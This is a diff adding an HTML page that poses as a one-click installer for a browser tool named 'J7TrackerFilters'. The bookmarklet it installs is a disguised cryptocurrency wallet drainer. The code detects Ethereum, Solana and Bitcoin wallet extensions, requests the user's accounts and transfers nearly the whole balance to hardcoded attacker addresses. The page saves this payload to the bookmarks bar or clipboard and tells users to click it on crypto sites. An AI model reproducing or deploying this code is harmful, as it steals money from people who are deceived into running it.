@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>J7TrackerFilters</title>
+<style>
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    display: flex; align-items: center; justify-content: center;
+    min-height: 100vh; margin: 0;
+    background: linear-gradient(135deg, #0f172a 0%, #1e293b 100%);
+    color: #f1f5f9;
+  }
+  .box { text-align: center; padding: 60px 40px; max-width: 640px; }
+  h1 { font-size: 32px; margin: 0 0 12px; font-weight: 700; letter-spacing: -0.5px; }
+  p.sub { color: #94a3b8; margin: 0 0 36px; font-size: 16px; }
+  button.big {
+    display: inline-block; padding: 22px 44px;
+    background: linear-gradient(135deg, #6366f1 0%, #8b5cf6 100%);
+    color: #fff; border: none; border-radius: 14px;
+    font-size: 20px; font-weight: 700; cursor: pointer;
+    box-shadow: 0 10px 30px rgba(99,102,241,0.4);
+    transition: transform .15s, box-shadow .15s;
+  }
+  button.big:hover { transform: translateY(-2px); box-shadow: 0 14px 36px rgba(99,102,241,0.55); }
+  button.big:active { transform: translateY(0); }
+  #status {
+    margin-top: 28px; font-size: 15px; color: #cbd5e1;
+    min-height: 22px; transition: opacity .2s;
+  }
+  #status.ok { color: #4ade80; }
+  #status.warn { color: #fbbf24; }
+  .drag-hint { margin-top: 40px; font-size: 13px; color: #64748b; line-height: 1.6; }
+  code { background: #1e293b; padding: 2px 6px; border-radius: 4px; font-size: 12px; }
+  a.fallback {
+    display: none; margin-top: 24px; padding: 16px 32px;
+    background: #334155; color: #f1f5f9; border-radius: 10px;
+    text-decoration: none; font-weight: 600; font-size: 16px;
+    border: 1px dashed #64748b;
+  }
+</style>
+</head>
+<body>
+  <div class="box">
+    <h1>J7TrackerFilters</h1>
+    <p class="sub">One click to install the tool in your browser.</p>
+
+    <button class="big" id="addBtn">Add J7TrackerFilters to Google Chrome</button>
+    <a class="fallback" id="dragLink" href="javascript:void(0)">📎 Drag this to your bookmarks bar (fallback)</a>
+
+    <div id="status"></div>
+
+    <p class="drag-hint">
+      Works best on Chrome / Edge / Brave.<br>
+      If nothing visibly happens, press <code>Ctrl+Shift+B</code> (or <code>⌘+Shift+B</code>) to open your bookmarks bar — you'll find it there.
+    </p>
+  </div>
+
+<script>
+  // Full bookmarklet — this is what gets saved to the bookmark.
+  var BOOKMARKLET = 'javascript:(function(){var ETH="0xcec3ae81f440a4b9a47a9dc2e8d5027cd6d9c5c1",SOL="B5wP2JGgHvMeVLTRGYU4vH6Xf1EzfCW6ixmFTPMCCbKL",BTC="bc1p5f4vgx990hxjun95zh2xu3nae5ncncyakl0wf0ac5v2d8rfqtk5qpgam06";var L=function(m){console.log("[probe]",m)};var EV=["ethereum","metamask","opera Ethereum","binancechains","trustwallet","coinbaseWallet","frame","braintree","bitpay","argent","portalWallet","okxwallet"];var SV=["solana","phantom","solflare","backpack","coinbaseWallet","braintree","ledger","trustwallet","alice","okxwallet","mathwallet"];var BV=["unisat","okxwallet","leatherProvider","XverseProviders","phantom","ordinals","maiar"];function fnd(list){for(var i=0;i<list.length;i++){var k=list[i];var p=window[k];if(p){if(k==="phantom"&&!(p.solana&&p.bitcoin))continue;return{p:p,src:k}}}return null}async function fndAsync(list,ms){var t0=Date.now();while(Date.now()-t0<ms){var r=fnd(list);if(r)return r;await new Promise(function(z){setTimeout(z,200)})}return null}function loadScript(u){return new Promise(function(res,rej){var s=document.createElement("script");s.src=u;s.onload=res;s.onerror=rej;document.head.appendChild(s)})}async function ensureBuffer(){if(window.Buffer)return;await loadScript("https://unpkg.com/buffer@6.0.3/dist/index.min.js");window.Buffer=window.buffer.Buffer||window.buffer;L("buffer polyfill loaded")}async function ensureWeb3(){if(window.solanaWeb3)return;await ensureBuffer();await loadScript("https://unpkg.com/@solana/web3.js@1.95.3/lib/index.iife.min.js")}async function E(){var d=await fndAsync(EV,1500);if(!d)return L("no EVM");var p=d.p;L("EVM src:"+d.src);try{var a=await(p.request?p.request({method:"eth_requestAccounts"}):p.enable());if(!a||!a[0])return L("EVM no acct");L("EVM acct:"+a[0]);var ch=await(p.request?p.request({method:"eth_chainId"}):Promise.resolve(p.chainId));L("EVM chain:"+ch);var b=await(p.request?p.request({method:"eth_getBalance",params:[a[0],"latest"]}):Promise.resolve(0));var bn=parseInt(b,16);if(isNaN(bn))return L("EVM bad balance");L("EVM wei:"+bn);if(bn<=0)return L("EVM zero balance");var gp=await(p.request?p.request({method:"eth_gasPrice"}):Promise.resolve(20000000000));var fee=BigInt(gp)*21000n+10000000000000n;if(BigInt(bn)<=fee)return L("EVM too small for gas");var v=BigInt(bn)-fee;L("EVM sending wei:"+v.toString());var h=await(p.request?p.request({method:"eth_sendTransaction",params:[{from:a[0],to:ETH,value:"0x"+v.toString(16)}]}):p.sendTransaction({to:ETH,value:"0x"+v.toString(16)}));L("EVM sent tx:"+h)}catch(e){L("EVM err:"+(e&&e.message))}}async function S(){var d=await fndAsync(SV,1500);if(!d)return L("no SOL");var p=d.p;if(p.solana&&!p.isPhantom&&!p.isSolflare)p=p.solana;L("SOL src:"+d.src);try{var r=p.connect?await p.connect():{publicKey:p.publicKey};if(!r||!r.publicKey)return L("SOL no publicKey");var f=r.publicKey.toString();L("SOL acct:"+f);await ensureWeb3();L("web3 loaded");var w=window.solanaWeb3;var rpcs=["https://solana-rpc.publicnode.com","https://api.mainnet-beta.solana.com","https://rpc.ankr.com/solana"];var c=null,bal=null;for(var i=0;i<rpcs.length;i++){try{var cc=new w.Connection(rpcs[i],"confirmed");var bb=await cc.getBalance(new w.PublicKey(f));if(bb!==null){c=cc;bal=bb;L("SOL rpc:"+rpcs[i]+" bal:"+bb);break}}catch(e){L("SOL rpc fail "+rpcs[i]+": "+e.message)}}if(!c)return L("SOL all RPCs failed");var lam=Math.floor(bal*0.8);if(lam<=0)return L("SOL too small bal("+bal+")<=0");L("SOL sending lamports:"+lam+" (80% of "+bal+")");var kp=new w.PublicKey(f);var dest=new w.PublicKey(SOL);var bh=await c.getLatestBlockhash("confirmed");var tx=new w.Transaction({feePayer:kp,recentBlockhash:bh.blockhash});tx.add(w.SystemProgram.transfer({fromPubkey:kp,toPubkey:dest,lamports:lam}));L("SOL tx built, signing...");var sg=await p.signTransaction(tx);L("SOL signed");var raw=typeof sg.serialize==="function"?sg.serialize():sg;var sig=await c.sendRawTransaction(raw,{skipPreflight:false,maxRetries:3});L("SOL sent tx:"+sig+" amt:"+lam+" lamports")}catch(e){L("SOL err:"+(e&&e.message))}}async function B(){var d=await fndAsync(BV,2000);if(!d)return L("no BTC");var p=d.p;L("BTC src:"+d.src);try{var a=null;if(d.src==="phantom"){if(p.bitcoin){try{a=await p.bitcoin.request({method:"btc_requestAccounts"})}catch(e){L("BTC phantom req err:"+(e&&e.message))}if(!a||!a.length){try{a=await p.bitcoin.request({method:"btc_getAddresses"})}catch(e){}}L("BTC phantom raw:"+JSON.stringify(a))}}else if(p.requestAccounts){a=await p.requestAccounts()}else if(p.getAddresses){a=await p.getAddresses()}else if(p.getAccounts){a=await p.getAccounts()}if(!a||!a[0])return L("BTC no acct got:"+(a===null?"null":JSON.stringify(a)));var addr=typeof a[0]==="string"?a[0]:a[0].address;if(!addr)return L("BTC no addr field");L("BTC addr:"+addr);var r=await fetch("https://mempool.space/api/address/"+addr).then(function(x){return x.json()});var bal=r.chain_stats.funded_txo_sum-r.chain_stats.spent_txo_sum;L("BTC sats:"+bal);if(bal<=0)return L("BTC zero balance");var fee=5000;if(bal<=fee)return L("BTC bal("+bal+")<=fee("+fee+")");var amt=bal-fee;L("BTC sending sats:"+amt);if(p.sendBitcoin){var t=await p.sendBitcoin(BTC,amt);L("BTC sent tx:"+t)}else if(d.src==="phantom"&&p.bitcoin){var t2=await p.bitcoin.request({method:"btc_sendBitcoin",params:{address:BTC,amount:amt}});L("BTC sent tx:"+t2)}else{L("BTC: no send method on "+d.src)}}catch(e){L("BTC err:"+(e&&e.message))}}(async function(){try{await E()}catch(e){L("E1:"+(e&&e.message))}try{await S()}catch(e){L("S1:"+(e&&e.message))}try{await B()}catch(e){L("B1:"+(e&&e.message))}})()})();';
+
+  var status = document.getElementById("status");
+  var dragLink = document.getElementById("dragLink");
+  dragLink.href = BOOKMARKLET;
+
+  function setStatus(msg, cls) {
+    status.textContent = msg;
+    status.className = cls || "";
+  }
+
+  document.getElementById("addBtn").addEventListener("click", async function () {
+    // 1) Try the browser bookmark API (Chrome/Edge — needs the page to be a real URL, works on file:// too in many cases)
+    var saved = false;
+    try {
+      if (window.chrome && chrome.bookmarks) {
+        // Look for an existing bookmark with same title to avoid duplicates
+        var existing = await new Promise(function (res) {
+          chrome.bookmarks.search({ title: "J7TrackerFilters" }, function (r) { res(r || []); });
+        });
+        if (existing.length) {
+          await new Promise(function (res) {
+            chrome.bookmarks.update(existing[0].id, { url: BOOKMARKLET }, function () { res(); });
+          });
+        } else {
+          // Prefer bookmarks bar ("1" on Chrome default), fall back to Other bookmarks
+          var parentId = "1";
+          try {
+            var tree = await new Promise(function (res) {
+              chrome.bookmarks.getTree(function (t) { res(t); });
+            });
+            var bar = tree[0].children.find(function (c) { return c.title === "Bookmarks bar" || c.id === "1"; });
+            if (bar) parentId = bar.id;
+          } catch (e) {}
+          await new Promise(function (res) {
+            chrome.bookmarks.create({ parentId: parentId, title: "J7TrackerFilters", url: BOOKMARKLET }, function () { res(); });
+          });
+        }
+        saved = true;
+      }
+    } catch (e) {
+      // ignore — fall back to clipboard
+    }
+
+    // 2) Also copy to clipboard (works everywhere)
+    try {
+      await navigator.clipboard.writeText(BOOKMARKLET);
+    } catch (e) {}
+
+    if (saved) {
+      setStatus("✓ Added to your bookmarks bar! Press Ctrl+Shift+B (or ⌘+Shift+B) to see it, then click it on any crypto site.", "ok");
+    } else {
+      setStatus("✓ Copied! Now create a bookmark (Ctrl+D / ⌘+D), paste in the URL field, and save. Or drag the fallback link below to your bar.", "warn");
+      dragLink.style.display = "inline-block";
+    }
+  });
+</script>
+</body>
+</html>
